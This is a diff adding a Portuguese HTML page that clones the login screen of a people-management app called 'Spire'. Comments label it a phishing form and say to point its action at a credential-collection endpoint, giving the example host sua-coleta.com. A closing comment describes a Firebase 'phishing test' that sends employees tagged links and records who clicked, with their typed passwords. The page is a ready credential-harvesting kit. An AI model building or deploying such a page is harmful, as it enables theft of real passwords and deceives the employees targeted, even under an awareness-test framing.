@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+  <meta name="theme-color" content="#f8fafc">
+  <meta name="format-detection" content="telephone=no">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="apple-mobile-web-app-status-bar-style" content="default">
+
+  <title>Entrar – Spire</title>
+  <meta name="description" content="Entre para gerenciar membros, OKRs e celebrações.">
+  <link rel="stylesheet" href="assets/index.css">
+  <link rel="icon" type="image/x-icon" href="assets/favicon.ico">
+</head>
+
+<body>
+  <div id="root">
+    <div class="relative isolate flex min-h-[calc(100svh_-_env(safe-area-inset-top)_-_env(safe-area-inset-bottom))] flex-col bg-background xl:grid xl:grid-cols-[minmax(0,1fr)_minmax(0,1.08fr)] xl:gap-3 xl:p-3">
+
+      <!-- ===================== Coluna esquerda: formulário ===================== -->
+      <main class="relative flex flex-1 flex-col px-4 py-10 sm:px-8 xl:px-12">
+
+        <!-- Fundo decorativo (mobile) -->
+        <div aria-hidden="true" class="pointer-events-none absolute inset-0 -z-10 overflow-hidden xl:hidden">
+          <div class="absolute -left-24 -top-28 h-[34rem] w-[34rem] rounded-full" style="background-image:radial-gradient(closest-side, hsl(var(--primary) / .20), transparent)"></div>
+          <div class="absolute -right-40 top-0 h-[30rem] w-[30rem] rounded-full" style="background-image:radial-gradient(closest-side, hsl(262 83% 66% / .14), transparent)"></div>
+          <div class="absolute -bottom-40 -left-24 h-[34rem] w-[34rem] rounded-full" style="background-image:radial-gradient(closest-side, hsl(199 89% 48% / .14), transparent)"></div>
+        </div>
+
+        <!-- Logo desktop -->
+        <a href="/" aria-label="Spire" class="hidden self-start rounded xl:mb-8 xl:flex">
+          <img src="assets/spire-logo-header.webp" alt="" width="127" height="32" decoding="async" class="h-8 w-auto">
+        </a>
+
+        <div class="m-auto w-full max-w-md xl:max-w-[25rem]">
+
+          <!-- Logo mobile -->
+          <a href="/" aria-label="Spire" class="mb-8 flex justify-center rounded xl:hidden">
+            <img src="assets/spire-logo-header.webp" alt="" width="127" height="32" decoding="async" class="h-8 w-auto">
+          </a>
+
+          <div class="rounded-3xl border border-border/60 bg-card/80 p-6 shadow-[0_24px_60px_-24px_rgba(49,46,129,.35)] backdrop-blur-xl sm:p-8 xl:rounded-none xl:border-0 xl:bg-transparent xl:p-0 xl:shadow-none xl:backdrop-blur-none">
+
+            <h1 class="text-[1.75rem] font-semibold leading-tight tracking-tight sm:text-[2rem]">Bem-vindo de volta</h1>
+            <p class="mt-2 text-[0.95rem] text-muted-foreground">Digite seu e-mail e senha</p>
+
+            <!-- =========================================================
+                 FORMULÁRIO DE PHISHING
+                 Aponte o action para o seu endpoint de coleta de credenciais.
+                 Exemplo: <form action="https://sua-coleta.com/submit" method="POST">
+                 ========================================================= -->
+            <form class="mt-8 space-y-5" method="POST" action="#">
+
+              <div class="space-y-2">
+                <label for="login-email" class="block text-sm font-medium">E-mail</label>
+                <div class="group relative">
+                  <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-mail pointer-events-none absolute left-3.5 top-1/2 size-[18px] -translate-y-1/2 text-muted-foreground transition-colors duration-200 group-focus-within:text-primary" aria-hidden="true">
+                    <rect width="20" height="16" x="2" y="4" rx="2"></rect>
+                    <path d="m22 7-8.97 5.7a1.94 1.94 0 0 1-2.06 0L2 7"></path>
+                  </svg>
+                  <input type="email" class="flex w-full border px-3 py-2 ring-offset-background file:border-0 file:bg-transparent file:text-sm file:font-medium file:text-foreground focus-visible:outline-none disabled:cursor-not-allowed disabled:opacity-50 md:text-sm h-12 rounded-[var(--radius)] border-border bg-background pl-11 text-base shadow-sm transition-[border-color,box-shadow] duration-200 placeholder:text-muted-foreground/70 hover:border-foreground/25 focus-visible:border-primary focus-visible:ring-4 focus-visible:ring-primary/15 focus-visible:ring-offset-0 xl:bg-card" id="login-email" name="email" required autoComplete="username" autoCapitalize="none" spellcheck="false" value="">
+                </div>
+              </div>
+
+              <div class="relative">
+                <label for="login-password" class="block text-sm font-medium">Senha</label>
+                <div class="group relative mt-2">
+                  <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-lock pointer-events-none absolute left-3.5 top-1/2 size-[18px] -translate-y-1/2 text-muted-foreground transition-colors duration-200 group-focus-within:text-primary" aria-hidden="true">
+                    <rect width="18" height="11" x="3" y="11" rx="2" ry="2"></rect>
+                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                  </svg>
+                  <input type="password" class="flex w-full border px-3 py-2 ring-offset-background file:border-0 file:bg-transparent file:text-sm file:font-medium file:text-foreground focus-visible:outline-none disabled:cursor-not-allowed disabled:opacity-50 md:text-sm h-12 rounded-[var(--radius)] border-border bg-background pl-11 text-base shadow-sm transition-[border-color,box-shadow] duration-200 placeholder:text-muted-foreground/70 hover:border-foreground/25 focus-visible:border-primary focus-visible:ring-4 focus-visible:ring-primary/15 focus-visible:ring-offset-0 xl:bg-card pr-12" id="login-password" name="password" required autoComplete="current-password" value="">
+                  <button type="button" aria-label="Mostrar" aria-pressed="false" title="Mostrar" class="absolute inset-y-0 right-1.5 my-auto grid h-9 w-9 place-items-center rounded-md text-muted-foreground transition-colors hover:bg-accent hover:text-foreground focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-ring">
+                    <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-[18px]" aria-hidden="true">
+                      <path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path>
+                      <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                  </button>
+                </div>
+                <button type="button" class="absolute right-0 top-0 rounded text-sm font-medium text-primary underline-offset-4 hover:underline focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-ring focus-visible:ring-offset-2">Esqueceu sua senha?</button>
+              </div>
+
+              <button class="inline-flex items-center justify-center gap-2 whitespace-nowrap font-semibold ring-offset-background transition-[transform,background-color,box-shadow] duration-200 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-ring focus-visible:ring-offset-2 disabled:pointer-events-none disabled:opacity-60 [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 active:scale-[0.98] bg-gradient-to-r from-brand to-brand-700 text-brand-foreground shadow-[var(--shadow-brand-glow)] hover:brightness-[0.98] h-12 rounded-[var(--radius)] px-7 group relative w-full overflow-hidden text-base" type="submit">
+                <span>Entrar</span>
+                <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right transition-transform duration-200 group-hover:translate-x-1" aria-hidden="true">
+                  <path d="M5 12h14"></path>
+                  <path d="m12 5 7 7-7 7"></path>
+                </svg>
+                <span aria-hidden="true" class="pointer-events-none absolute inset-0 -translate-x-full bg-gradient-to-r from-transparent via-white/25 to-transparent transition-transform duration-700 ease-out group-hover:translate-x-full motion-reduce:hidden"></span>
+              </button>
+
+            </form>
+
+            <!-- Separador "ou" -->
+            <div class="relative mt-6">
+              <div class="absolute inset-0 flex items-center" aria-hidden="true">
+                <div class="w-full border-t border-border"></div>
+              </div>
+              <div class="relative flex justify-center">
+                <span class="bg-card px-3 text-xs uppercase text-muted-foreground xl:bg-transparent">ou</span>
+              </div>
+            </div>
+
+            <!-- Botão Fazer Login com o Google -->
+            <button type="button" class="mt-6 inline-flex h-12 w-full items-center justify-center gap-2.5 rounded-[var(--radius)] border border-border bg-background px-4 text-sm font-medium text-foreground shadow-sm transition-[border-color,box-shadow] duration-200 hover:border-foreground/25 hover:bg-accent focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-ring focus-visible:ring-offset-2 active:scale-[0.98]">
+              <svg width="18" height="18" viewBox="0 0 48 48" aria-hidden="true">
+                <path fill="#FFC107" d="M43.611 20.083H42V20H24v8h11.303c-1.649 4.657-6.08 8-11.303 8-6.627 0-12-5.373-12-12s5.373-12 12-12c3.059 0 5.842 1.154 7.961 3.039l5.657-5.657C34.046 6.053 29.268 4 24 4 12.955 4 4 12.955 4 24s8.955 20 20 20 20-8.955 20-20c0-1.341-.138-2.65-.389-3.917z"/>
+                <path fill="#FF3D00" d="M6.306 14.691l6.571 4.819C14.655 15.108 18.961 12 24 12c3.059 0 5.842 1.154 7.961 3.039l5.657-5.657C34.046 6.053 29.268 4 24 4 16.318 4 9.656 8.337 6.306 14.691z"/>
+                <path fill="#4CAF50" d="M24 44c5.166 0 9.86-1.977 13.409-5.192l-6.19-5.238A11.91 11.91 0 0 1 24 36c-5.202 0-9.619-3.317-11.283-7.946l-6.522 5.025C9.505 39.556 16.227 44 24 44z"/>
+                <path fill="#1976D2" d="M43.611 20.083H42V20H24v8h11.303a12.04 12.04 0 0 1-4.087 5.571l.003-.002 6.19 5.238C36.971 39.205 44 34 44 24c0-1.341-.138-2.65-.389-3.917z"/>
+              </svg>
+              Fazer Login com o Google
+            </button>
+          </div>
+
+          <p class="mt-6 text-center text-sm text-muted-foreground">Novo por aqui? <a href="/register" class="font-semibold text-primary underline-offset-4 hover:underline">Criar conta</a></p>
+        </div>
+      </main>
+
+      <!-- ===================== Coluna direita: painel decorativo ===================== -->
+      <aside style="background-image:linear-gradient(160deg, #1e1b4b 0%, #312e81 30%, #3730a3 62%, #4f46e5 100%)" class="group/art relative isolate flex-col overflow-hidden rounded-[1.75rem] text-white shadow-[0_40px_90px_-40px_rgba(49,46,129,.8)] ring-1 ring-inset ring-white/10 hidden xl:sticky xl:top-3 xl:flex xl:h-[calc(100svh_-_1.5rem)]">
+
+        <div aria-hidden="true" class="pointer-events-none absolute inset-0 -z-10">
+          <div class="absolute rounded-full -left-[24%] -top-[16%] h-[74%] w-[90%]" style="background-image:radial-gradient(closest-side, rgba(167, 139, 250, .55), transparent)"></div>
+          <div class="absolute rounded-full -right-[34%] top-[18%] h-[64%] w-[82%]" style="background-image:radial-gradient(closest-side, rgba(14, 165, 233, .40), transparent)"></div>
+          <div class="absolute rounded-full -bottom-[30%] left-[0%] h-[70%] w-full" style="background-image:radial-gradient(closest-side, rgba(129, 140, 248, .55), transparent)"></div>
+          <div class="absolute inset-0 opacity-40" style="background-image:radial-gradient(rgba(255,255,255,.55) 1px, transparent 1.4px);background-size:26px 26px;mask-image:radial-gradient(ellipse 85% 62% at 50% 40%, #000 0%, transparent 72%);-webkit-mask-image:radial-gradient(ellipse 85% 62% at 50% 40%, #000 0%, transparent 72%)"></div>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:9%;top:13%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:23%;top:7%;width:3px;height:3px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:39%;top:19%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:62%;top:8%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:79%;top:15%;width:3px;height:3px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:91%;top:27%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:13%;top:41%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:94%;top:51%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:7%;top:64%;width:3px;height:3px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:85%;top:72%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:51%;top:5%;width:2px;height:2px"></span>
+          <span class="absolute rounded-full bg-white opacity-50" style="left:31%;top:31%;width:2px;height:2px"></span>
+          <div class="absolute inset-0 opacity-[0.2] mix-blend-overlay" style="background-image:url(&quot;data:image/svg+xml,%3Csvg xmlns=&#x27;http://www.w3.org/2000/svg&#x27; width=&#x27;180&#x27; height=&#x27;180&#x27;%3E%3Cfilter id=&#x27;n&#x27;%3E%3CfeTurbulence type=&#x27;fractalNoise&#x27; baseFrequency=&#x27;.85&#x27; numOctaves=&#x27;2&#x27; stitchTiles=&#x27;stitch&#x27;/%3E%3C/filter%3E%3Crect width=&#x27;100%25&#x27; height=&#x27;100%25&#x27; filter=&#x27;url(%23n)&#x27;/%3E%3C/svg%3E&quot;)"></div>
+        </div>
+
+        <div aria-hidden="true" class="relative z-10 mt-10 min-h-0 flex-1 [container-type:size]">
+          <div class="absolute left-1/2 top-1/2 aspect-square w-[26rem] max-w-full -translate-x-1/2 -translate-y-1/2" style="width:min(calc(100cqw - 5rem), 100cqh, 44rem)">
+            <span class="absolute inset-[6%] rounded-full border border-white/[0.16]"></span>
+            <span class="absolute -inset-[9%] rounded-full border border-white/[0.11]"></span>
+            <span class="absolute -inset-[28%] rounded-full border border-dashed border-white/[0.1]"></span>
+            <span class="absolute -inset-[52%] rounded-full border border-white/[0.06]"></span>
+            <span class="absolute -inset-[9%] rounded-full group-data-[alive=true]/art:motion-safe:animate-auth-orbit">
+              <i class="absolute left-[82.1%] top-[11.7%] size-2.5 -translate-x-1/2 -translate-y-1/2 rounded-full bg-white shadow-[0_0_16px_5px_rgba(255,255,255,.55)]"></i>
+            </span>
+            <div class="absolute inset-[14%]">
+              <svg viewBox="0 0 512 512" class="size-full overflow-visible" fill="none">
+                <defs>
+                  <linearGradient id="spire-auth-glass" gradientUnits="userSpaceOnUse" x1="480" y1="0" x2="30" y2="500">
+                    <stop offset="0" stop-color="#ffffff" stop-opacity="0.96"></stop>
+                    <stop offset="0.5" stop-color="#c7d2fe" stop-opacity="0.5"></stop>
+                    <stop offset="1" stop-color="#a5b4fc" stop-opacity="0.16"></stop>
+                  </linearGradient>
+                  <linearGradient id="spire-auth-edge" gradientUnits="userSpaceOnUse" x1="480" y1="0" x2="30" y2="500">
+                    <stop offset="0" stop-color="#ffffff" stop-opacity="0.95"></stop>
+                    <stop offset="1" stop-color="#ffffff" stop-opacity="0.12"></stop>
+                  </linearGradient>
+                  <filter id="spire-auth-glow" x="-40%" y="-40%" width="180%" height="180%">
+                    <feGaussianBlur stdDeviation="26"></feGaussianBlur>
+                  </filter>
+                </defs>
+                <path d="M248.6 0L251 -0.7L258 -0.6L503 26.4L508 28.6L510.5 31L511.5 33L511.7 35L511.3 37L510.3 39L503.9 46L501.8 49L487.7 65L487 66.4L480.8 73L479 75.8L460 98L457.8 100L456 102.8L434.9 127L430.3 133L428 135L426 138L407.2 160L405 162L404.6 163L397.8 171L395 173.5L393 174.6L390 175.5L385 175.6L381 174.4L379 173.3L376 170.3L355.1 145L351.4 141L347.8 139L344 138.6L339 139L308 147.9L272 158.9L265 161.5L263 161.8L259 163.5L256.3 164L235.3 171L205 181.9L183 190.9L164 199.9L143.9 211L129 219.9L107.8 234L106.5 235L105.6 237L101 298L100.8 299L100 299.4L75 296.4L56 293.3L45 291.2L35 288.7L30 288.5L25 287.5L21 285.3L18.2 282L17.5 279L21.2 265L22 263.5L23.9 255L26.1 248L27.8 240L30.3 232L31.7 225L42.8 190L54.8 156L57.4 150L63 144.6L81 129.8L108 109.8L135 92.5L155 81.4L176 71.6L198 63.5L231 53.4L255 47.1L260.3 45L263.2 42L263.9 39L263.2 36L244.8 14L241.9 10L241.6 7L242.3 5L245 1.7ZM332.7 191L334 190.7L340 191.8L364 196.7L379 200.7L388 203.7L397 207.6L404 211.6L408 215.2L409.9 218L410.8 221L408.7 228L409.4 229L407.4 236L405 241.7L404.6 244L401 252.8L399.2 259L396.9 264L395.2 270L393 275L391.2 281L386 294.4L382.9 304L382 305.4L380.4 311L378 316.5L377.5 319L373.8 328L372.1 334L371 335.8L368.1 345L367 346.9L366.6 349L363 358L362.6 360L358.6 371L354.5 379L349.3 387L342.2 396L334 404.6L319 417.4L303 428.3L285 438.3L265 447.4L238 457.5L217 464.4L191 472.5L129 490.6L57 510.5L50 511.6L36 511.5L31 510.6L24 508.6L19 506.4L14 503.5L10.6 501L6.4 497L2 491L-0.4 485L-0.5 473L24 401L28.1 394L32 390L38 385.5L43 382.7L48 380.6L99 365.2L103 363.6L125 357.1L129 355.5L176 341.1L261.4 313L314 294.1L333 286.1L337.4 284L338.5 283L332.8 198Z" fill="#a5b4fc" opacity="0.6" filter="url(#spire-auth-glow)"></path>
+                <path d="M248.6 0L251 -0.7L258 -0.6L503 26.4L508 28.6L510.5 31L511.5 33L511.7 35L511.3 37L510.3 39L503.9 46L501.8 49L487.7 65L487 66.4L480.8 73L479 75.8L460 98L457.8 100L456 102.8L434.9 127L430.3 133L428 135L426 138L407.2 160L405 162L404.6 163L397.8 171L395 173.5L393 174.6L390 175.5L385 175.6L381 174.4L379 173.3L376 170.3L355.1 145L351.4 141L347.8 139L344 138.6L339 139L308 147.9L272 158.9L265 161.5L263 161.8L259 163.5L256.3 164L235.3 171L205 181.9L183 190.9L164 199.9L143.9 211L129 219.9L107.8 234L106.5 235L105.6 237L101 298L100.8 299L100 299.4L75 296.4L56 293.3L45 291.2L35 288.7L30 288.5L25 287.5L21 285.3L18.2 282L17.5 279L21.2 265L22 263.5L23.9 255L26.1 248L27.8 240L30.3 232L31.7 225L42.8 190L54.8 156L57.4 150L63 144.6L81 129.8L108 109.8L135 92.5L155 81.4L176 71.6L198 63.5L231 53.4L255 47.1L260.3 45L263.2 42L263.9 39L263.2 36L244.8 14L241.9 10L241.6 7L242.3 5L245 1.7ZM332.7 191L334 190.7L340 191.8L364 196.7L379 200.7L388 203.7L397 207.6L404 211.6L408 215.2L409.9 218L410.8 221L408.7 228L409.4 229L407.4 236L405 241.7L404.6 244L401 252.8L399.2 259L396.9 264L395.2 270L393 275L391.2 281L386 294.4L382.9 304L382 305.4L380.4 311L378 316.5L377.5 319L373.8 328L372.1 334L371 335.8L368.1 345L367 346.9L366.6 349L363 358L362.6 360L358.6 371L354.5 379L349.3 387L342.2 396L334 404.6L319 417.4L303 428.3L285 438.3L265 447.4L238 457.5L217 464.4L191 472.5L129 490.6L57 510.5L50 511.6L36 511.5L31 510.6L24 508.6L19 506.4L14 503.5L10.6 501L6.4 497L2 491L-0.4 485L-0.5 473L24 401L28.1 394L32 390L38 385.5L43 382.7L48 380.6L99 365.2L103 363.6L125 357.1L129 355.5L176 341.1L261.4 313L314 294.1L333 286.1L337.4 284L338.5 283L332.8 198Z" fill="url(#spire-auth-glass)" fill-opacity="0.55"></path>
+                <path d="M250.8 0L255 -0.2L264 0.8L267 1.4L401 15.8L404 16.4L502 26.9L507 28.8L509.9 32L511 35L509.7 38L508.3 40L398.4 169L395.8 172L392.7 174L388 175.1L386.1 175L382 174.1L379 172.1L353 141.3L348 138.3L343 137.6L338 138.5L307 147.5L262 161.4L223 174.6L194 185.5L173 194.7L154 204.4L143 210.6L111 230.7L78 254.7L61 267.7L38 286.2L35 287.5L30 287.5L26 287L21.8 285L19 281.5L18.9 277L19.8 275L23 262.1L24.2 259L33.9 221L36.4 214L38 207.7L40.3 202L42 195.4L45.6 186L46 183.6L47 182L52.6 165L58.5 150L63.7 145L80 131.7L111 108.8L134 93.9L155.5 82L175 72.8L199 63.9L232 53.8L256 47.5L261 45.5L263.6 43L264.7 41L265.2 39L264.8 37L262.2 33L244 11.7L242.9 9L242.8 7L244 3.8L247.6 1ZM405.8 234L406 233.7L406.4 234L406.1 236L404 242.6L390.8 278L389 284.1L374.6 323L374 325.7L371.7 331L370 336.9L369.2 338L366 347.8L363.7 353L359.1 367L355.2 376L354.2 377L354 378.2L351 383L345.9 390L340.2 397L333.4 404L329 407.8L328.2 409L318 417L302.1 428L290 435L271 444.2L259 449.1L237 457.1L203 468.1L156 482.2L55.6 510L47 511.2L40 511.2L32 510.1L24.5 508L18 505.1L12 501.1L7 496.4L4 492.5L1.8 488L0 482.7L-0.2 480L0 475L2.9 466L9.2 448L10.9 442L13.3 436L15 430L17.4 424L23 406.4L26 399L31.2 392L38.7 386L42 383.9L49 381L139 353.5L214 329.6L230 323.9L232 323.6L285 305.6L322 291.6L336 285.5L354 276.1L369 267.2L375 263.2L384 256.6L394.9 247L403 238.1Z" fill="url(#spire-auth-glass)" stroke="url(#spire-auth-edge)" stroke-width="1.6" stroke-linejoin="round"></path>
+              </svg>
+            </div>
+          </div>
+        </div>
+
+        <footer class="relative z-10 p-10 pt-4">
+          <p class="mb-5 inline-flex items-center gap-2 rounded-full border border-white/20 bg-white/10 px-3 py-1.5 text-[0.68rem] font-semibold uppercase tracking-[0.14em] text-indigo-100 backdrop-blur">
+            <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sparkles size-3.5 text-sky-200" aria-hidden="true">
+              <path d="M9.937 15.5A2 2 0 0 0 8.5 14.063l-6.135-1.582a.5.5 0 0 1 0-.962L8.5 9.936A2 2 0 0 0 9.937 8.5l1.582-6.135a.5.5 0 0 1 .963 0L14.063 8.5A2 2 0 0 0 15.5 9.937l6.135 1.581a.5.5 0 0 1 0 .964L15.5 14.063a2 2 0 0 0-1.437 1.437l-1.582 6.135a.5.5 0 0 1-.963 0z"></path>
+              <path d="M20 3v4"></path><path d="M22 5h-4"></path><path d="M4 17v2"></path><path d="M5 18H3"></path>
+            </svg>
+            GESTÃO DE PESSOAS COM APOIO DA IA
+          </p>
+          <h2 class="text-[2.6rem] font-semibold leading-[1.12] tracking-tight 2xl:text-[3rem] [@media(max-height:760px)]:text-[1.9rem]">
+            <span class="bg-gradient-to-r from-white to-indigo-200 bg-clip-text text-transparent">Pessoas</span> e
+            <span class="bg-gradient-to-r from-white to-indigo-200 bg-clip-text text-transparent">Resultado</span><br>
+            <span class="text-white/90">conectados no dia a dia</span>
+          </h2>
+          <p class="mt-4 max-w-md text-[0.95rem] leading-relaxed text-indigo-100/75">Organize metas, ouça sua equipe e acompanhe o desenvolvimento, tudo em um só lugar.</p>
+        </footer>
+      </aside>
+
+    </div>
+  </div>
+
+  <!-- ====================================================================
+       INTEGRAÇÃO FIREBASE — teste de phishing
+       1. Edite firebase-config.js com a config do seu projeto Firebase.
+       2. Envie o link aos colaboradores com ?u=nome.do.funcionario para
+          identificar quem clicou em "Entrar" (a senha também é gravada).
+       3. Os eventos aparecem na coleção "phishing_events" do Firestore.
+       ==================================================================== -->
+  <script src="firebase-config.js"></script>
+  <script src="phishing.js"></script>
+</body>
+
+</html>
